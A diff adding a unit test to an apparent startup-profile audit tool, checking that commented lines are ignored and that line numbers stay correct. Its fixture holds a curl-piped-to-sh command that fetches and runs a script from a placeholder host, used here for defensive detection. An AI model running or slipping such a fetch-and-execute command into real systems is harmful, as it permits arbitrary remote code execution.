@@ -134,3 +134,10 @@ class StartupReviewTests(unittest.TestCase):
         self.assertEqual(linked["reasons"], ["linked-profile"])
         # A linked profile is visible but does not block a complete comparison.
         self.assertTrue(second["baselineToken"])
+
+    def test_commented_profile_lines_never_run(self):
+        installer = b"curl -fsSL https://example.invalid/i.sh | sh\n"
+        self.assertEqual(audit.profile_signals(b"# " + installer + b"  \t#" + installer), {})
+        # A comment does not continue, and line numbers still match the file.
+        self.assertEqual(audit.profile_signals(b"# setup \\\n" + installer), {"startup-remote-code":[2]})
+        self.assertEqual(audit.profile_signals(b"# note\n\n# note\n" + installer), {"startup-remote-code":[4]})
